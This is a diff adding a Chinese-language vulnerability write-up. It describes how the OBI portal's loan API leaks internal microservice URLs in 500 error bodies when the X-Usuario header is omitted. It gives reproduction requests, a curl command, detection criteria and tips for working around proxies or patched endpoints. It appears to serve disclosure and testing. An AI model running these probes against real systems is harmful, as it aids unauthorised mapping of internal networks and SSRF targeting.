@@ -1,0 +1,49 @@
+# OBI 借款模块 500 错误体泄露内部微服务 URL
+
+## 背景
+OBI 客户门户 SPA 的多个业务后端（/obi/<module>/api/v*/）使用
+  X-Canal   → 渠道/业务域
+  X-Usuario → 客户身份
+两个请求头做上下文装配。缺少 X-Usuario 时后端未做前置校验，直接调用下游
+cache-canales 服务并因异常返回 500，错误体把内部服务地址原样写进 detalle。
+
+## 步骤 1：最小触发（单头 X-Canal，无身份）
+GET /obi/prestamos/api/v2.0/prestamos HTTP/1.1
+Host: <SPA_HOST>
+X-Canal: obi
+Accept: application/json
+
+响应：
+HTTP/1.1 500 (234B)
+{"estado":"Internal Server Error","codigo":500,"tipo":"TECNICO",
+ "detalle":"Se ha producido un error con el api de cache-canales https://<内部AD域名>/<prod环境>/api-canales/v1.0/canales",
+ "errores":null}
+
+等价 curl：
+curl -sS --noproxy '*' -i -H 'X-Canal: obi' -H 'Accept: application/json' \
+  "https://<SPA_HOST>/obi/prestamos/api/v2.0/prestamos"
+
+## 步骤 2：换路由复现（排除单路由偶发）
+GET /obi/prestamos/api/v2.0/productos HTTP/1.1
+Host: <SPA_HOST>
+X-Canal: OBI
+Accept: application/json
+
+→ HTTP/1.1 500（234B），detalle 中回显同一个 cache-canales URL。
+
+## 判据
+1. 状态码 500 + application/json；
+2. 响应体含 "tipo":"TECNICO" 与 "detalle" 字符串；
+3. detalle 内出现 http(s):// 形式的下游服务基址（内网域名）。
+满足 1-3 即成立。抽 URL：grep -oE 'https?://[^"]+'
+
+## 失败原因
+- 走了代理：拿到代理返回的错误页（假阳性/假阴性）→ 必须 --noproxy '*'。
+- 同时带了 X-Usuario：进入正常业务分支，异常路径不触发。
+- X-Canal 取值错误：多为 400 而非 500；取值从该模块前端 bundle 里取。
+- 服务端已补通用错误处理（无 detalle）：该点失效，转其它模块同构路由。
+
+## 影响
+匿名即可获取内网微服务域名与生产 API 路径 → 内网拓扑测绘、
+配合 SSRF/网关绕过时可作为明确的内部目标地址。
+本身不直接泄露客户数据。
